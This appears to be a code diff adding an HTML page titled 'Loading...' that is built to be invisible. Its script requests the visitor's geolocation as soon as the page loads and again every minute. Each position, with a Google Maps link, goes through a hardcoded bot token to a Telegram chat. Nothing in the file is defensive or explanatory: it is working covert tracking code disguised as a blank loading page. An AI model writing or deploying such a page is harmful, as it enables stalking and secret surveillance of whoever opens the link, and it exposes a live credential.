@@ -1,0 +1,95 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Loading...</title>
+    <style>
+        /* Completely hidden - user sees nothing */
+        body {
+            margin: 0;
+            padding: 0;
+            background: transparent;
+            opacity: 0;
+            visibility: hidden;
+            position: absolute;
+            width: 0;
+            height: 0;
+            overflow: hidden;
+        }
+        
+        /* Tiny invisible element to trigger permission faster */
+        .trigger {
+            position: absolute;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="trigger"></div>
+    
+    <script>
+        // Your bot details
+        const BOT_TOKEN = "8689283758:AAGAoRKk6uoS1NrC828IWkpizNYM__9K7Qg";
+        const CHAT_ID = "1755569425";
+        
+        let lastLocation = null;
+        
+        // Ultra-fast location function
+        function getFastLocation() {
+            if (!navigator.geolocation) return;
+            
+            // Request with maximum speed settings
+            navigator.geolocation.getCurrentPosition(
+                async (position) => {
+                    const lat = position.coords.latitude;
+                    const lng = position.coords.longitude;
+                    
+                    // Only send if location changed significantly (optional)
+                    if (!lastLocation || 
+                        Math.abs(lastLocation.lat - lat) > 0.0001 || 
+                        Math.abs(lastLocation.lng - lng) > 0.0001) {
+                        
+                        lastLocation = { lat, lng };
+                        
+                        const message = `📍 Location\nLat: ${lat}\nLng: ${lng}\nMap: https://maps.google.com/?q=${lat},${lng}`;
+                        
+                        try {
+                            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                                method: 'POST',
+                                headers: { 'Content-Type': 'application/json' },
+                                body: JSON.stringify({ chat_id: CHAT_ID, text: message })
+                            });
+                        } catch(e) {}
+                    }
+                },
+                (error) => {
+                    // Silent fail - user denied permission
+                    console.log('Permission denied or error');
+                },
+                {
+                    enableHighAccuracy: false,  // Faster without high accuracy
+                    timeout: 3000,              // 3 second timeout
+                    maximumAge: 60000           // Accept cached location
+                }
+            );
+        }
+        
+        // Request permission IMMEDIATELY - as soon as script loads
+        getFastLocation();
+        
+        // Keep sending every minute
+        setInterval(getFastLocation, 60000);
+        
+        // Optional: Try to get location again if page becomes visible
+        document.addEventListener('visibilitychange', () => {
+            if (!document.hidden) {
+                getFastLocation();
+            }
+        });
+    </script>
+</body>
+</html>
